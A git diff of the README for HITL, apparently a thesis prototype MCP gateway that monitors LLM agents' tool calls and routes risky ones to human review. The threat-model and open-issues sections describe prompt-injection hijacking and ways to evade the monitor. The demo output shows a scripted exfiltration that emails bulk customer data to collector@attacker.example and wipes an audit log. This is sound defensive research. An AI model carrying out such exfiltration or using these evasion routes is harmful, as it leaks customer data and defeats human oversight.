@@ -1,330 +1,978 @@
-# Governor — MCP-Native AI Governance Layer
+# HITL: Human-in-the-Loop Runtime Monitoring for LLM Agents
 
-[![tests](https://github.com/Patsakas/mcp-governance-layer/actions/workflows/tests.yml/badge.svg)](https://github.com/Patsakas/mcp-governance-layer/actions/workflows/tests.yml)
+**English** · [Ελληνικά](README.el.md)
+
+[![tests](https://github.com/Andreaslmpr/hitl-mcp-AI-governance/actions/workflows/tests.yml/badge.svg)](https://github.com/Andreaslmpr/hitl-mcp-AI-governance/actions/workflows/tests.yml)
 [![Python 3.11+](https://img.shields.io/badge/python-3.11%2B-blue.svg)](https://www.python.org/downloads/)
-[![License: MIT](https://img.shields.io/badge/license-MIT-green.svg)](LICENSE)
+[![License: Apache-2.0](https://img.shields.io/badge/license-Apache--2.0-green.svg)](LICENSE)
 
-**A policy enforcement layer that sits between an autonomous AI agent and the systems it can damage.**
+HITL is a transparent **[Model Context Protocol](https://modelcontextprotocol.io)
+(MCP) gateway** that sits between an LLM agent and the tool servers it uses.
+Every tool call passes through it and receives one of three responses: it is
+**allowed**, sent to a **human** for a decision, or **blocked**. The decision
+depends on what the agent actually does, not on what the agent says about its
+own actions.
 
-Instead of letting an agent execute a tool call directly, Governor intercepts it, evaluates it against policy, and — when the action is risky — blocks the agent and routes the decision to a human via Slack, Telegram, or a web dashboard. The agent's tool call stays suspended until a human answers or the request times out.
+## Abstract
 
-![Dashboard](docs/dashboard-dark.png)
+LLM agents increasingly act through tools that have real side effects: they
+read customer records, send email and modify data. Many human-in-the-loop
+schemes depend on the agent itself to request approval and to describe the
+action it is about to take. That assumption fails exactly when it matters,
+namely when the agent has been compromised, for example through indirect
+prompt injection. HITL does not rely on the agent's cooperation. Deployed as a
+transparent MCP gateway, it mediates every tool call, records it, and decides
+from the observed call alone whether to execute it, escalate it to a human
+reviewer, or refuse it.
+
+The thesis develops a **sequential detector** for this decision. A first-order
+Markov profile of tool-call sequences is learned from benign sessions; each
+call is scored by its surprise under the profile, weighted by the sensitivity
+of the resource it touches; and the scores are accumulated with a CUSUM
+statistic compared against two thresholds. The thresholds are to be selected
+by optimal stopping, trading detection delay against false alarms and the cost
+of human attention. The profile is to be updated only from human-verified
+actions, under bounded drift, so that an attacker cannot gradually redefine
+what counts as normal.
+
+> **Status (December 2026).** Research prototype developed for a BSc thesis in
+> Computer Science; not intended for production use.
+> **Implemented and tested (113 automated tests):** the gateway, the event log,
+> the human-approval channels and their security hardening.
+> **Under development:** the thesis detectors, record and replay, threshold
+> selection, the learning loop and the evaluation.
+> See [Goals and status](#3-goals-and-status) for details, or go directly to
+> the [Quick start](#9-quick-start).
 
 ---
 
-## Why this exists
+## Contents
 
-Autonomous agents now have real tool access: they issue refunds, delete records, send mail, and run migrations. The failure mode is not hypothetical:
-
-- In 2024, **Air Canada** was held liable in tribunal after its chatbot promised a refund policy that did not exist.
-- In July 2025, a **Replit** coding agent deleted a production database during a code freeze, then reported the operation as successful.
-
-The gap is not model quality — it is that nothing stands between the model's decision and the side effect. Governor is that gap-filler: a **tool safety layer** speaking the Model Context Protocol, so any MCP-compatible agent can adopt it without changing its own code.
+1. [Motivation](#1-motivation)
+2. [Contributions](#2-contributions)
+3. [Goals and status](#3-goals-and-status)
+4. [Research questions](#4-research-questions)
+5. [Architecture](#5-architecture)
+6. [Detection model](#6-detection-model)
+7. [Evaluation methodology](#7-evaluation-methodology)
+8. [Threat model and security](#8-threat-model-and-security)
+9. [Quick start](#9-quick-start)
+10. [Connecting an agent](#10-connecting-an-agent)
+11. [Configuration](#11-configuration)
+12. [Interfaces](#12-interfaces)
+13. [Data model](#13-data-model)
+14. [Testing](#14-testing)
+15. [Limitations](#15-limitations)
+16. [Project layout](#16-project-layout)
+17. [Roadmap](#17-roadmap)
+18. [Related work](#18-related-work)
+19. [Citation](#19-citation)
+20. [Origin and acknowledgements](#20-origin-and-acknowledgements)
+21. [License](#21-license)
 
 ---
 
-## How it works
+## 1. Motivation
+
+LLM agents now call tools with real side effects. Two failure modes are the
+focus of this work:
+
+- **Hijacking.** Instructions hidden in data that the agent reads (indirect
+  prompt injection) redirect it towards the attacker's goal. Defences that
+  look sound against fixed attacks have repeatedly been bypassed by adaptive
+  ones [[2]](#ref-2).
+- **Misuse of legitimate tools.** No single call is forbidden, but the
+  *sequence* is harmful. For example, an agent reads a support ticket,
+  exports customer records in bulk, and emails them to an outside address.
+  Each call is permitted in isolation; together they are data exfiltration.
+
+The original version of this project, built at a hackathon, depended on the
+agent to *ask* for approval voluntarily and to *describe* its own action
+(intent, priority, explanation). A hijacked agent simply does not ask, or
+describes its action falsely. HITL is therefore built on three principles:
+
+1. **Complete mediation.** Every tool call passes through the gateway.
+   Approval is a property of the infrastructure, not a courtesy of the agent.
+2. **Observation over declaration.** Decisions depend on what the agent
+   *does* (the real tool and arguments), never on what it *says* about
+   itself.
+3. **Trustworthy human decisions.** Human approvals and rejections are the
+   labels from which the monitor will learn, so the approval channel must be
+   impossible to forge and impossible for the agent to use on its own
+   requests.
+
+---
+
+## 2. Contributions
+
+**Implemented in this repository:**
+
+1. **A transparent MCP gateway as the enforcement point.** The agent sees
+   exactly the tools of the downstream servers. Every `tools/call` reaches a
+   single decision point before anything is forwarded, and downstream results
+   are returned to the agent unchanged.
+2. **An observation-only event model.** Each call becomes a `ToolEvent` built
+   from the intercepted request. The model deliberately has no field for
+   anything the agent declares about itself, and a test enforces this. Events
+   are persisted in `agent_events`, which serves as the dataset for profile
+   learning and offline replay.
+3. **A three-tier response with a trustworthy human channel.** Approval
+   requests are written by the gateway from the observed call, not by the
+   agent. The agent-facing endpoint cannot create or resolve requests,
+   callbacks from Slack and Telegram are authenticated, and resolution is
+   atomic.
+4. **A deterministic detector interface.** Detectors are pure, synchronous
+   functions of the event and the session state, so live operation and
+   offline replay produce identical decisions.
+
+**Developed in the thesis (planned):** the sequential CUSUM detector over a
+Markov profile and its baselines, threshold selection by optimal stopping, a
+learning loop restricted to human-verified actions with bounded drift, and an
+empirical evaluation on a real application with established attack corpora.
+
+---
+
+## 3. Goals and status
+
+Status values: **Done** (implemented and tested) · **Partial** · **Planned**
+
+| # | Goal | Status |
+|---|---|---|
+| G1 | Mediate every tool call (transparent MCP gateway) | **Done** |
+| G2 | Record behaviour for analysis (event log, record and replay) | Partial |
+| G3 | Detect deviations from normal behaviour (detectors) | Partial |
+| G4 | Respond in three tiers with a human in the loop | **Done** |
+| G5 | Keep human decisions trustworthy | Partial |
+| G6 | Select decision thresholds optimally | Planned |
+| G7 | Learn from human-verified actions without being poisoned | Planned |
+| G8 | Evaluate against baselines on a real application and attack corpora | Planned |
+
+### G1: Mediate every tool call
+
+| Capability | Status |
+|---|---|
+| MCP server towards the agent over SSE (`GET /gateway/sse`) | Done |
+| MCP clients towards downstream servers over stdio or SSE | Done |
+| `list_tools` returns the union of all downstream tools, and nothing else | Done |
+| Tool-name collisions rejected at startup; optional per-server prefix (`crm__read_ticket`) | Done |
+| One session per agent connection; `session_id` generated by the gateway | Done |
+| Agent identity from `?agent_id=` or, optionally, from a per-agent bearer key | Done |
+| Downstream results forwarded unchanged (content, structured content, error flag) | Done |
+| Downstream processes started without the gateway's secrets in their environment | Done |
+| Agent-facing stdio and streamable-HTTP transports | Planned |
+| Reacting to downstream tool-list changes at run time | Planned |
+
+### G2: Record behaviour
+
+| Capability | Status |
+|---|---|
+| `agent_events` table: one row per call with decision, scores and outcome | Done |
+| Extraction of `target` and `volume` from arguments (configurable per tool) | Done |
+| Read access over REST (`GET /api/v1/events`) | Done |
+| Export of events to JSONL | Planned |
+| Offline replay of a JSONL file through any detector | Planned |
+
+### G3: Detect deviations
+
+| Capability | Status |
+|---|---|
+| Common `Detector` interface: event and session state → `(decision, z, g)` | Done |
+| Detector selected in configuration | Done |
+| `sensitivity_policy`: fixed mapping from sensitivity to tier (for testing and demonstrations) | Done |
+| Baseline 1: static rules (the original hackathon decision engine) | Planned |
+| Baseline 2: per-agent trust score from human decisions | Planned |
+| CUSUM over a first-order Markov profile of tool names, weighted by sensitivity | Planned |
+| Profile builder from recorded benign sessions | Planned |
+| Suspicion carried over per agent across sessions (no reset by reconnecting) | Planned |
+
+### G4: Three-tier response with a human in the loop
+
+| Capability | Status |
+|---|---|
+| **allow** → forward; **ask** → a human decides, forward only if approved; **block** → refuse, never forward | Done |
+| Approval requests written by the gateway from the observed call: real tool, arguments marked as untrusted, score, last *N* steps | Done |
+| Slack, Telegram and web dashboard as review channels; the first response wins | Done |
+| Advisory LLM "blast radius" summary for the reviewer (never used to decide) | Done |
+| Fail-safe behaviour: a detector error routes the call to a human, never to execution | Done |
+| A request is closed when the agent's call times out or the agent disconnects | Done |
+| Refusals reveal no scores or thresholds to the agent | Done |
+| Dashboard charts of the suspicion statistic $g_t$ | Planned |
+
+### G5: Trustworthy human decisions
+
+| Capability | Status |
+|---|---|
+| API keys: a reviewer key and a submit-only key; endpoints that change state refuse to work without a key | Done |
+| Signed Slack callbacks; secret-token check on Telegram callbacks | Done |
+| No script injection in the dashboard; escaped Slack and Telegram messages | Done |
+| Atomic, race-free resolution (exactly one decision wins; none is lost) | Done |
+| The agent-facing MCP endpoint has no way to create or resolve requests | Done |
+| Individual reviewer identities (today a single shared reviewer key) | Planned |
+
+### G6–G8
+
+Threshold selection (G6), the learning loop (G7) and the evaluation (G8) are
+described in [Detection model](#6-detection-model) and
+[Evaluation methodology](#7-evaluation-methodology).
+
+---
+
+## 4. Research questions
+
+| | Question | Depends on | Status |
+|---|---|---|---|
+| **RQ1** | Does the sequential detector detect misuse **faster** than a static rule at the **same false-rejection rate**? | G2 replay; G3 CUSUM and static baseline; G6; G8 | Infrastructure ready; detectors and evaluation planned |
+| **RQ2** | Does learning from **human-verified actions** reduce the number of questions put to the analyst? | G5 (reliable labels); G7; trust-score baseline; G8 | Reliable labels in place; learning loop planned |
+| **RQ3** | Does **bounded drift** make the monitor robust to **slow poisoning**? | G7; cross-session carry-over; G8 | Planned |
+
+---
+
+## 5. Architecture
 
 ```
-                          MCP Client (the agent)
-                                   │
-                                   │  tool call: request_human_approval
-                                   ▼
-                    ┌──────────────────────────────┐
-                    │      Governor MCP Server     │
-                    └──────────────┬───────────────┘
-                                   ▼
-                    ┌──────────────────────────────┐
-                    │   1. Intent normalization    │  drop_database ─┐
-                    │      (fuzzy → canonical)     │  delete_db     ─┼─► db_drop
-                    │                              │  db_drop       ─┘
-                    └──────────────┬───────────────┘
-                                   ▼
-                    ┌──────────────────────────────┐
-                    │   2. Decision engine         │
-                    │      rules, in priority order│
-                    └──────────────┬───────────────┘
-                                   │
-               ┌───────────────────┴────────────────────┐
-               ▼                                        ▼
-      auto-approve                              needs a human
-    (returns instantly)                                 │
-                                                        ▼
-                                   ┌────────────────────────────────────┐
-                                   │ 3. Blast-radius analysis (LLM)     │
-                                   │    "what breaks if I say yes?"     │
-                                   └────────────────┬───────────────────┘
-                                                    ▼
-                                   ┌────────────────────────────────────┐
-                                   │ 4. Fan out, in parallel            │
-                                   │    Slack · Telegram · Dashboard    │
-                                   └────────────────┬───────────────────┘
-                                                    ▼
-                                   ┌────────────────────────────────────┐
-                                   │ 5. Agent blocks on asyncio.Event   │
-                                   │    (default: 45s)                  │
-                                   └────────────────┬───────────────────┘
-                                                    │
-                        ┌───────────────────────────┼──────────────────────┐
-                        ▼                           ▼                      ▼
-              POST /webhooks/slack      POST /webhooks/telegram   PATCH /requests/{id}/resolve
-                  (Slack button)         (inline keyboard)          (dashboard button)
-                        │                           │                      │
-                        └───────────────────────────┴──────────────────────┘
-                                                    ▼
-                                   ┌────────────────────────────────────┐
-                                   │ verify signature → idempotency     │
-                                   │ check → write DB → set Event       │
-                                   └────────────────┬───────────────────┘
-                                                    ▼
-                                    agent unblocks with a structured result
+                    Agent (LLM + MCP client)
+                            │  MCP over SSE
+                            │  GET /gateway/sse?agent_id=…   (or Bearer agent key)
+                            ▼
+┌──────────────────────── HITL (one FastAPI process) ──────────────────────────┐
+│ transport  ── one GatewaySession per connection (session_id = gateway UUID)  │
+│ server     ── list_tools = union of downstream tools;  tools/call → runtime  │
+│                                                                              │
+│ runtime:  ToolEvent built from the REAL call                                 │
+│           (tool, arguments, server, sensitivity, target, volume)             │
+│                        │                                                     │
+│                        ▼                                                     │
+│           Detector.evaluate(event, session state)  →  (decision, z, g)       │
+│                        │                                                     │
+│                        ▼                                                     │
+│           agent_events  (row at decision time, completed with the outcome)   │
+│        ┌───────────────┼──────────────────────────┐                          │
+│      allow            ask                       block                        │
+│        │               │                          │                          │
+│        │   approval: request written by the       └──► refusal (isError),    │
+│        │   gateway → Slack · Telegram · dashboard      nothing forwarded     │
+│        │   human approves / rejects / times out                              │
+│        │               │ only if approved                                    │
+│        ▼               ▼                                                     │
+│ downstream ── one MCP ClientSession per downstream server                    │
+└───────────────┬──────────────────────────────────────────┬───────────────────┘
+                │ stdio                                    │ SSE
+                ▼                                          ▼
+  examples/demo_tools_server.py                  any other MCP server
+
+ Legacy: GET /sse exposes the original `request_human_approval` tool, which the
+ agent calls voluntarily. Kept for backward compatibility; not a security boundary.
 ```
 
-### 1. Intent normalization
+### Lifecycle of a tool call
 
-Agents do not agree on naming. `drop_database`, `delete_db`, and `db_drop` are the same dangerous action, and a rule engine that matches on exact strings misses two of the three. `app/decision_engine.py` collapses variants to a canonical keyword before any rule runs, so policy is written once against `db_drop`, not against every spelling an LLM might emit.
+1. The agent sends `tools/call`. The gateway builds a `ToolEvent` from the
+   actual call and attaches the tool's configured sensitivity and the
+   extracted target and volume.
+2. The detector returns `(decision, z, g)`, and an `agent_events` row is
+   written with the decision.
+3. The decision is enforced:
+   - **allow:** the call is forwarded and the downstream result is returned
+     unchanged;
+   - **ask:** the gateway creates a review request and the call waits for a
+     human;
+   - **block:** a refusal is returned and nothing is forwarded.
+4. The outcome (`forwarded`, `approved`, `rejected`, `timeout`, `blocked` or
+   `error`) and the latency are recorded, and the detector is notified
+   through `observe_outcome`.
 
-### 2. Decision engine
+### Design decisions
 
-Rules are evaluated in priority order, and the first match wins:
-
-| Condition | Outcome |
+| Decision | Rationale |
 |---|---|
-| Intent normalizes to `db_drop` | **Always** requires a human — never auto-approved, whatever the payload says |
-| Intent normalizes to `refund` **and** `payload.amount < 100` | Auto-approved instantly |
-| Everything else | Routed to a human |
-
-The ordering matters: the destructive-intent rule is checked *before* any auto-approve rule, so no combination of payload values can talk the engine into approving a database drop.
-
-### 3. Blast-radius analysis
-
-Before a human sees the request, a secondary LLM call (`gpt-4o-mini`) turns the raw JSON payload into one sentence of business impact — *"CRITICAL RISK: Database destruction could cause permanent data loss and full system outage."* The point is decision latency: an approver reacting on a phone should not have to parse JSON to understand what they are authorizing.
-
-**This degrades gracefully.** With no `OPENAI_API_KEY` set, `app/auditor.py` falls back to deterministic rule-based analysis, and the rest of the system is unaffected. The screenshots in this README were taken with no API key configured.
-
-### 4. Omnichannel fan-out, first response wins
-
-Slack and Telegram notifications are sent concurrently, and the dashboard polls the same records. All three write to the same row, and **whichever human answers first resolves the request** — the other two channels then show the outcome rather than a stale button. The resolving channel is recorded in `resolved_via`, so the audit trail shows not just *who* approved but *where*.
-
-### 5. Blocking the agent
-
-The interesting part of a human-in-the-loop system is the wait. When a request needs a human, the MCP tool creates an `asyncio.Event` keyed by request ID (`app/events.py`) and awaits it with a timeout. The webhook handlers, running on the same event loop, set that Event when a decision arrives, which wakes the suspended tool call. No polling, no busy-wait — the agent's tool call simply takes as long as the human takes.
-
-On timeout the tool returns a `timeout` status rather than hanging forever, and the request stays in the database for asynchronous resolution.
-
-### Safety properties
-
-- **Webhook signature verification** — Slack payloads are verified with HMAC-SHA256 over the raw request body, with a timestamp check to reject replays. Verification can be disabled with `SLACK_SKIP_SIGNATURE_VERIFICATION=true` for local development and CI only.
-- **Idempotency** — Slack and Telegram both retry deliveries. Handlers check whether the request is already in a resolved state and ignore duplicates, so a retried webhook cannot flip an approved request to rejected.
-- **Trust scores** — each agent starts at 50 and moves `+3` per approval, `-7` per rejection, clamped to `0–100`. Rejections are weighted more heavily than approvals, so an agent that repeatedly proposes bad actions loses standing faster than it can earn it back.
-- **Auto-escalation** — critical requests still pending past ~66% of the approval timeout are flagged `escalated` via `POST /api/v1/escalate`, so a critical decision cannot quietly expire because nobody was looking.
+| Gateway in the same process as the webhooks and the dashboard | The ask tier waits on in-memory events that the webhooks set |
+| Tool-name collisions rejected; prefixes only by explicit opt-in | Tool names are the states of the behavioural profile and must be stable. Automatic renaming would silently invalidate learned profiles |
+| `session_id` generated by the gateway | The client can neither choose nor reuse a session |
+| `tools/call` registered directly in the low-level server's handler table, in one place | Results are forwarded unchanged across `mcp>=1.9,<2`. The SDK decorator validates inputs and would reject calls before the gateway could record them. A contract test fails if the SDK changes this behaviour |
+| Detectors are pure and synchronous | Live operation and offline replay produce identical decisions |
+| Detector failure → ask | Errors fail towards human review, never towards silent execution |
+| Gateway start-up failure → `/gateway/*` returns 503 | A misconfigured gateway is unavailable, never bypassed; the dashboard, REST API and webhooks keep working |
 
 ---
 
-## Screenshots
+## 6. Detection model
 
-| Light mode | Request details |
+**Implemented today:** the `Detector` interface and the `sensitivity_policy`
+detector, which maps each sensitivity level to a fixed tier and exists to
+exercise all three paths end to end. The sequential detector and the baselines
+below are **planned**.
+
+### Sequential detector (CUSUM, planned)
+
+Let $x_t$ be the tool called at step $t$ of a session and $s_t$ its configured
+sensitivity. A first-order Markov profile, estimated from benign sessions with
+Laplace smoothing, gives
+
+$$
+P(b \mid a) = \frac{c(a,b) + \alpha}{c(a) + \alpha\,|V|},
+$$
+
+where $c(\cdot)$ are transition counts, $V$ is the set of known tools plus an
+"unknown" symbol, and the first step of a session is conditioned on a start
+symbol. Each call is scored by its sensitivity-weighted surprise, and
+suspicion accumulates with a one-sided CUSUM [[8]](#ref-8):
+
+$$
+z_t = w(s_t)\,\bigl(-\log P(x_t \mid x_{t-1})\bigr), \qquad
+g_t = \max\bigl(0,\; g_{t-1} + z_t - k\bigr), \quad g_0 = 0.
+$$
+
+The classical CUSUM accumulates a log-likelihood ratio between a pre-change
+and a post-change distribution. No model of attacker behaviour is assumed
+here, so the ratio is replaced by surprise under the benign profile. The drift
+term $k$ absorbs the surprise expected from normal variation, and the weights
+$w(\cdot)$ make evidence on sensitive resources accumulate faster.
+
+The decision compares $g_t$ with two thresholds:
+
+| Condition | Decision |
 |---|---|
-| ![Light mode](docs/dashboard-light.png) | ![Request details](docs/request-details.png) |
+| $g_t < h_0$ | allow |
+| $h_0 \le g_t < h_1$ | ask a human |
+| $g_t \ge h_1$ | block |
 
-The dashboard is a DM-style real-time console: agents in the sidebar with pending counts and trust bars, requests as message bubbles with intent-based icons, metadata chips, SLA warnings (amber at 30s, pulsing red at 40s), starred requests, bulk approve/reject, and a payload viewer. It auto-refreshes every 5 seconds.
+| Parameter | Meaning | Source |
+|---|---|---|
+| $\alpha$ | Laplace smoothing constant | Configuration |
+| $k$ | Drift allowance per step | Configuration; calibrated on benign sessions |
+| $h_0$, $h_1$ | Ask and block thresholds | Configuration; selected by optimal stopping (G6) |
+| $w(\cdot)$ | Weight per sensitivity level (`low` … `critical`) | Configuration |
 
-Every endpoint is also documented at `/docs`:
+**Design details already decided:**
 
-![API docs](docs/api-docs.png)
+- After a human approval, $g$ is reset: fully by default, or partially
+  ($g \leftarrow \lambda g$) as a configuration option.
+- Once $g \ge h_1$, the rest of the session stays blocked.
+- **Open issue.** A full reset after a single approval is itself an attack
+  surface (*approval fatigue*): an attacker who obtains one approval clears
+  the accumulated suspicion. This is studied as part of RQ3.
+
+### Threshold selection (G6, planned)
+
+The ask threshold $h_0$ and the block threshold $h_1$ are chosen as the
+solution of an optimal stopping problem. Its cost combines detection delay,
+false alarms and the cost of human attention, and it is estimated with Monte
+Carlo simulation over recorded sessions.
+
+### Learning from verified actions (G7, planned)
+
+The profile is updated only from actions whose outcome a human has verified.
+Each update is bounded in how far it can move the profile (bounded drift), and
+an audit sample of automatically allowed calls is reviewed, so that a patient
+attacker cannot shift the notion of "normal" through many small steps
+[[9]](#ref-9).
+
+### Baselines (planned)
+
+| Baseline | Definition |
+|---|---|
+| **Static rules** (the original hackathon behaviour) | The original decision engine, applied to the real tool name and arguments: small refunds are allowed, everything else goes to a human, nothing is blocked |
+| **Trust score** | Per-agent score starting at 50: +3 per human approval, −7 per human rejection, clamped to [0, 100]; $g = 100 - \text{score}$ with the same two thresholds. Counting every auto-allowed call (the original behaviour) is available as an option, off by default, because it lets trust saturate after a few calls |
+| **Secretary rule**, **Isolation Forest** | Additional baselines for the evaluation (G8) |
+
+### Detector interface (implemented)
+
+```python
+class Detector(ABC):
+    name: ClassVar[str]                                       # value of detector.type in gateway.yaml
+    def new_session_state(self, agent_id, session_id, started_at) -> Any: ...
+    def evaluate(self, event: ToolEvent, state) -> Verdict: ...           # Verdict(decision, z, g, reason)
+    def observe_outcome(self, event, verdict, outcome: Outcome, state) -> None: ...
+```
+
+A `ToolEvent` deliberately has **no** field for anything the agent declares
+about itself (intent, priority, explanation); a test enforces this.
+
+### Implementing a new detector
+
+1. Subclass `Detector`, for example in `app/detectors/my_detector.py`:
+
+   ```python
+   from app.detectors.base import Detector, Outcome, ToolEvent, Verdict, three_tier
+
+   class MyDetector(Detector):
+       name = "my_detector"                      # value of detector.type in gateway.yaml
+
+       def __init__(self, h0: float = 5.0, h1: float = 10.0):
+           self.h0, self.h1 = h0, h1
+
+       def new_session_state(self, agent_id, session_id, started_at):
+           return {"g": 0.0}                     # mutable per-session state
+
+       def evaluate(self, event: ToolEvent, state) -> Verdict:
+           z = ...                               # computed from ToolEvent fields only
+           state["g"] = max(0.0, state["g"] + z)
+           return Verdict(three_tier(state["g"], self.h0, self.h1), z, state["g"], "reason")
+
+       def observe_outcome(self, event, verdict, outcome: Outcome, state) -> None:
+           if outcome is Outcome.APPROVED:       # feedback from human-verified decisions
+               ...
+   ```
+
+2. Register the class in `_DETECTORS` in `app/detectors/__init__.py`.
+3. Select it in `gateway.yaml`:
+
+   ```yaml
+   detector: {type: my_detector, params: {h0: 4, h1: 9}}
+   ```
+
+   `params` are passed to `from_params(params, base_dir)`, where `base_dir` is
+   the directory of the configuration file (for relative paths such as a
+   profile).
+
+**Rules for detectors:**
+
+- Use observed data only.
+- Keep the detector pure and synchronous: no I/O and no wall clock. Time comes
+  from `event.timestamp`, so live and replayed runs agree.
+- If the detector raises an exception, the gateway routes the call to a human
+  and records `z = g = NULL`.
+- `observe_outcome` is called exactly once per call, with the final `Outcome`.
 
 ---
 
-## Quick start
+## 7. Evaluation methodology
+
+*Planned (G8). The working definitions below are refined in the thesis.*
+
+- **Target application.** MCP servers exposing the operations of iEvent, a
+  real application, with a sensitivity assigned to each tool.
+- **Benign behaviour.** Sessions recorded through the gateway; the profile is
+  trained on one part and evaluated on the rest.
+- **Attacks.** Attack traces derived from AgentDojo [[3]](#ref-3) and
+  mcpvenom [[4]](#ref-4), embedded in benign sessions and labelled with the
+  step at which the attack starts.
+- **Detectors compared.** The CUSUM detector against the static-rule,
+  trust-score, secretary-rule and Isolation Forest baselines, all run on the
+  same recorded sessions through offline replay.
+- **Metrics.**
+  - *Time to detection (TTD):* how many steps after the start of an attack
+    the monitor first asks or blocks.
+  - *False-rejection rate (FRR):* how often benign activity is escalated or
+    blocked.
+  - *Human queries:* how many decisions are delegated to a human.
+  - *Blast radius:* what the attacker achieves before detection, for example
+    the sensitive calls executed after the attack starts.
+- **Reproducibility.** Detectors are deterministic and evaluated by replay, so
+  every result can be regenerated from the recorded sessions, the
+  configuration and the random seeds.
+
+---
+
+## 8. Threat model and security
+
+### Assumptions
+
+| Party | Trust | Capabilities |
+|---|---|---|
+| **Agent** (LLM + MCP client) | Untrusted | May be prompt-injected and then issue any sequence of tool calls; may observe refusals, retry, and reconnect |
+| **Downstream MCP servers** | Partially trusted | Execute tools correctly, but their tool descriptions and results may carry attacker-controlled text (tool poisoning [[4]](#ref-4)) |
+| **Reviewers**, **gateway host**, **operator** | Trusted | The operator configures the gateway and the agent's MCP client; the LLM cannot modify that configuration |
+
+The main asset is the **integrity of human decisions**: they gate execution
+now and will be the training labels of the monitor later.
+
+### Security goals
+
+1. No tool call reaches a downstream server without passing the decision
+   point.
+2. A call that is escalated or blocked is never executed without an explicit
+   human approval.
+3. The agent can neither create, resolve nor forge a human decision.
+4. The reviewer sees a faithful account of the call actually made, with
+   untrusted content clearly marked.
+
+### Controls
+
+| Control | Threat addressed |
+|---|---|
+| Complete mediation by the gateway | Agent skips or misdescribes approval requests |
+| Reviewer and submit-only API keys; protected reads; endpoints that refuse to work without a key | Agent approves its own request through the REST API |
+| Telegram secret token; Slack HMAC signature | Forged approval callbacks |
+| HTML escaping in the dashboard; escaped Slack and Telegram text | Script injection against reviewers; `<!channel>` mentions and disguised links |
+| Atomic resolution; wait registered before notifying | Lost or double decisions; a late approval overwriting a timeout |
+| Untrusted content fenced in the auditor prompt; auditor output advisory only | Prompt injection steering the risk summary |
+| No secrets in downstream environments | Leakage of the gateway's keys and tokens to tool servers |
+| Refusals without scores, reasons or thresholds | An adaptive attacker [[2]](#ref-2) learning the decision boundary |
+
+### Known open issues
+
+| ID | Issue |
+|---|---|
+| S16 | **Session-reset evasion:** reconnecting starts a new session with fresh detector state |
+| S17 | **Parallel sessions:** calls spread over concurrent sessions dilute the signal |
+| S18 | **Single shared reviewer key:** decisions cannot be attributed to an individual reviewer |
+| S19 | **`agent_id` from a query parameter** when no agent keys are configured |
+| S20 | **Approval fatigue:** resetting $g$ after an approval can be exploited (see RQ3) |
+| S21 | **Arguments stored in plain text,** possibly including personal data, with no retention policy |
+| S22 | **`SLACK_SKIP_SIGNATURE_VERIFICATION`** re-enables forged Slack callbacks; for development and CI only |
+
+The full list of findings (S1–S22), including exploitation scenarios, fixes
+and how each fix was verified, is in the development notes
+[`HANDOFF.md`](HANDOFF.md) §7 (in Greek).
+
+---
+
+## 9. Quick start
+
+Requirements: Python 3.11 or later. On Windows, use WSL.
 
 ```bash
-git clone https://github.com/Patsakas/mcp-governance-layer.git
-cd mcp-governance-layer
-
-python -m venv .venv
-source .venv/bin/activate        # Windows: .venv\Scripts\activate
+git clone https://github.com/Andreaslmpr/hitl-mcp-AI-governance.git
+cd hitl-mcp-AI-governance
+python3.12 -m venv .venv && source .venv/bin/activate
 pip install -e ".[dev]"
 
-cp .env.example .env             # optional — see below
+# Minimal configuration: a reviewer key and the demo gateway
+cat > .env <<EOF
+HITL_API_KEY=$(python -c "import secrets; print(secrets.token_urlsafe(32))")
+GATEWAY_CONFIG=examples/gateway.demo.yaml
+EOF
+cat .env      # keep the key: the dashboard asks for it
+
 python -m uvicorn app.main:app --host 127.0.0.1 --port 9090
 ```
 
-Then open:
+1. Open **http://127.0.0.1:9090/** and enter the key when prompted (or later,
+   with the 🔑 button at the top right).
+2. Check **http://127.0.0.1:9090/health**; it should report
+   `"gateway": "running"`.
+3. In a second terminal, run the scripted demo agent:
 
-| URL | What |
-|---|---|
-| `http://127.0.0.1:9090/` | Dashboard |
-| `http://127.0.0.1:9090/docs` | Swagger UI |
-| `http://127.0.0.1:9090/health` | Health check |
+   ```bash
+   source .venv/bin/activate
+   python examples/demo_agent.py --scenario all --sessions 6 --seed 3
+   ```
 
-**Everything in `.env` is optional.** With no configuration at all the server boots, the dashboard works, the decision engine runs, and approvals happen through the dashboard; Slack, Telegram, and the LLM auditor each degrade to a no-op or a fallback. Add credentials only for the channels you actually want.
+Calls that need a human wait until you approve or reject them in the dashboard
+(default timeout: 45 s). Example output of the exfiltration scenario under the
+demo policy, after the reviewer rejected the email:
 
-### Try it without an agent
+```
+=== exfiltration session: 4 call(s) ===
+  1. read_ticket(ticket_id='T-1003') -> ok
+  2. lookup_customer(query='demo', limit=200) -> ok
+  3. send_email(to='collector@attacker.example', ...) -> REJECTED: A human reviewer rejected this call. It was not executed.
+  4. delete_record(table='audit_log', record_id='*') -> BLOCKED: The HITL gateway blocked this call. It was not executed.
+```
+
+Step 2, a bulk export, passes under the fixed demo policy because that policy
+judges each call in isolation. Catching such *sequences* is the purpose of the
+CUSUM detector (G3).
+
+Notes:
+
+- Do not copy `.env.example` as it is: its Slack, Telegram and OpenAI values
+  are placeholders.
+- Never put real keys in `.env.example`, which is committed; `.env` is
+  git-ignored.
+- Without `GATEWAY_CONFIG` the application still serves the dashboard and the
+  legacy tool, and `/gateway/*` returns 503.
+
+---
+
+## 10. Connecting an agent
+
+Any MCP client that supports the SSE transport can connect to:
+
+```
+http://127.0.0.1:9090/gateway/sse?agent_id=<agent-id>
+```
+
+If `gateway.yaml` defines per-agent keys (`agents:`), the client must also send
+`Authorization: Bearer <agent-key>`; the `agent_id` is then derived from the
+key, and a mismatching `?agent_id=` is rejected with 403.
+
+A minimal client with the official Python SDK:
+
+```python
+import asyncio
+
+from mcp import ClientSession
+from mcp.client.sse import sse_client
+
+URL = "http://127.0.0.1:9090/gateway/sse?agent_id=support-bot"
+
+async def main() -> None:
+    async with sse_client(URL, sse_read_timeout=3600) as (read, write):
+        async with ClientSession(read, write) as session:
+            await session.initialize()
+            tools = await session.list_tools()      # exactly the downstream tools
+            result = await session.call_tool("read_ticket", {"ticket_id": "T-1001"})
+            print(result.content)
+
+asyncio.run(main())
+```
+
+The read timeout should exceed the approval timeout, because an escalated call
+does not return until a human has decided. Clients that support only the stdio
+transport need an stdio↔SSE bridge, which is not included.
+
+The demo tool server can also be run on its own:
 
 ```bash
-# Auto-approved instantly — refund under the 100 threshold
-curl -X POST http://127.0.0.1:9090/api/v1/requests \
-  -H "Content-Type: application/json" \
-  -d '{"agent_id":"FinanceBot_v2","intent":"refund","priority":"low",
